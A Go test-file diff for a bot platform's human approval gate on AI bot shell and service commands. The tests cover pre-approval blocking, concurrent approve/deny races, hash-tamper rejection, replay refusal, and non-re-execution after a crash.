+	if _, err := h.engine.SendUserMessage(ctx, bot.ID, "u1", "reload services"); err != nil {
+		t.Fatalf("SendUserMessage: %v", err)
+	}
+	apr := h.waitPending(t, bot.ID)
+	if apr.Payload.Tool != model.BashApprovalToolPodServices || apr.Payload.ServiceAction != "reload" {
+		t.Fatalf("unexpected pod_services approval payload: %+v", apr.Payload)
+	}
+	svcSB.mu.Lock()
+	reloadsBefore := svcSB.reloads
+	svcSB.mu.Unlock()
+	if reloadsBefore != 0 {
+		t.Fatalf("pod_services reload must NOT execute before approval, got %d", reloadsBefore)
+	}
+
+	if _, err := h.engine.ResolveBashApproval(ctx, bot.ID, apr.ID, "u1", model.BashApprovalActionRequest{
+		Decision:      "approve",
+		CommandSHA256: apr.CommandSHA256,
+	}, true); err != nil {
+		t.Fatalf("ResolveBashApproval: %v", err)
+	}
+	h.waitState(t, bot.ID, model.BotStateSleeping)
+
+	svcSB.mu.Lock()
+	reloadsAfter := svcSB.reloads
+	svcSB.mu.Unlock()
+	if reloadsAfter != 1 {
+		t.Fatalf("expected pod_services reload to run once after approval, got %d", reloadsAfter)
+	}
+}
+
+// TestSecurityConcurrentApproveDenyAndSinglePending exercises concurrency under -race.
+func TestSecurityConcurrentApproveDenyAndSinglePending(t *testing.T) {
+	h := newSQLiteActorHarness(t, "")
+	ctx := context.Background()
+
+	pol := model.PodBashApprovalPolicy{Mode: model.BashApprovalModeAll}
+	pod, _ := h.st.CreatePod(ctx, model.Pod{
+		ID: "p-race", OwnerUserID: "u1", Slug: "racepod", DisplayName: "Race", SandboxImage: "ratchet-sandbox:latest",
+		BashApprovalPolicy: &pol,
+	})
+	bot, _ := h.st.CreateBot(ctx, model.Bot{ID: "b-race", PodID: pod.ID, Name: "b1", DisplayName: "B1", Model: "m-race"})
+
+	var created, alreadyOpen int32
+	var firstID string
+	var idMu sync.Mutex
+	var wg sync.WaitGroup
+	for i := 0; i < 16; i++ {
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+			p := model.BashApprovalPayload{Tool: model.BashApprovalToolBash, Command: "echo hi", Cwd: "/workspace"}
+			apr, err := h.st.CreateBashApproval(ctx, model.BashApproval{
+				PodID: pod.ID, BotID: bot.ID, Status: model.BashApprovalStatusPending,
+				CommandSHA256: model.ComputeBashApprovalHash(pod.ID, bot.ID, p), Payload: p, CreatedAt: h.curNow(),
+			})
+			if err == nil {
+				atomic.AddInt32(&created, 1)
+				idMu.Lock()
+				firstID = apr.ID
+				idMu.Unlock()
+			} else if errors.Is(err, model.ErrBashApprovalAlreadyOpen) {
+				atomic.AddInt32(&alreadyOpen, 1)
+			}
+		}()
+	}
+	wg.Wait()
+	if created != 1 || alreadyOpen != 15 {
+		t.Fatalf("single pending race failed: created=%d alreadyOpen=%d", created, alreadyOpen)
+	}
+
+	h.llm.byModel["m-race"] = []model.ChatResponse{{Content: "after"}}
+	var winners int32
+	for i := 0; i < 12; i++ {
+		wg.Add(1)
+		go func(n int) {
+			defer wg.Done()
+			dec := "approve"
+			if n%2 == 1 {
+				dec = "deny"
+			}
+			_, err := h.engine.ResolveBashApproval(ctx, bot.ID, firstID, "u1", model.BashApprovalActionRequest{
+				Decision: dec,
+			}, true)
+			if err == nil {
+				atomic.AddInt32(&winners, 1)
+			}
+		}(i)
+	}
+	wg.Wait()
+	if winners != 1 {
+		t.Fatalf("expected strictly 1 winner in concurrent approve/deny race, got %d", winners)
+	}
+	h.waitState(t, bot.ID, model.BotStateSleeping)
+	if len(h.bashCmds()) > 1 {
+		t.Fatalf("command executed more than once: %v", h.bashCmds())
+	}
+}
+
+// TestSecurityHashTamperReplayAndCrashRunning verifies hash binding, replay refusal,
+// and crash-while-running non-re-execution.
+func TestSecurityHashTamperReplayAndCrashRunning(t *testing.T) {
+	h := newSQLiteActorHarness(t, "")
+	ctx := context.Background()
+
+	pol := model.PodBashApprovalPolicy{Mode: model.BashApprovalModeAll}
+	pod, _ := h.st.CreatePod(ctx, model.Pod{
+		ID: "p-int", OwnerUserID: "u1", Slug: "integrity", DisplayName: "Integrity", SandboxImage: "ratchet-sandbox:latest",
+		BashApprovalPolicy: &pol,
+	})
+	bot, _ := h.st.CreateBot(ctx, model.Bot{ID: "b-int", PodID: pod.ID, Name: "b1", DisplayName: "B1", Model: "m-int"})
+
+	p := model.BashApprovalPayload{Tool: model.BashApprovalToolBash, Command: "echo safe", Cwd: "/workspace"}
+	apr, err := h.st.CreateBashApproval(ctx, model.BashApproval{
+		PodID: pod.ID, BotID: bot.ID, Status: model.BashApprovalStatusPending,
+		CommandSHA256: model.ComputeBashApprovalHash(pod.ID, bot.ID, p), Payload: p, CreatedAt: h.curNow(),
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if _, err := h.st.ApproveBashApproval(ctx, apr.ID, bot.ID, "u1", "0000badhash", "", h.curNow()); !errors.Is(err, model.ErrBashApprovalHashMismatch) {
+		t.Fatalf("expected ErrBashApprovalHashMismatch, got %v", err)
+	}
+	if _, err := h.st.ApproveBashApproval(ctx, apr.ID, bot.ID, "u1", apr.CommandSHA256, "", h.curNow()); err != nil {
+		t.Fatalf("ApproveBashApproval: %v", err)
+	}
+	if _, err := h.st.ApproveBashApproval(ctx, apr.ID, bot.ID, "u1", apr.CommandSHA256, "", h.curNow()); !errors.Is(err, model.ErrBashApprovalNotPending) {
+		t.Fatalf("expected ErrBashApprovalNotPending on replay, got %v", err)
+	}
+	if _, err := h.st.ClaimApprovedBashApprovalForRun(ctx, apr.ID, bot.ID); err != nil {
+		t.Fatalf("ClaimApprovedBashApprovalForRun: %v", err)
+	}
+	if _, err := h.st.ClaimApprovedBashApprovalForRun(ctx, apr.ID, bot.ID); !errors.Is(err, model.ErrBashApprovalNotApproved) {
+		t.Fatalf("expected ErrBashApprovalNotApproved on second claim, got %v", err)
+	}
+	h.llm.byModel["m-int"] = []model.ChatResponse{{Content: "recovered"}}
+	h.engine.RecoverInterruptedTurns(ctx)
+	h.waitState(t, bot.ID, model.BotStateSleeping)
+	got, err := h.st.GetBashApproval(ctx, apr.ID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if got.Status != model.BashApprovalStatusInterrupted {
+		t.Fatalf("expected interrupted after crash recovery, got %s", got.Status)
+	}
+	if len(h.bashCmds()) != 0 {
+		t.Fatalf("crashed running approval must NEVER re-run, ran: %v", h.bashCmds())
+	}
+}
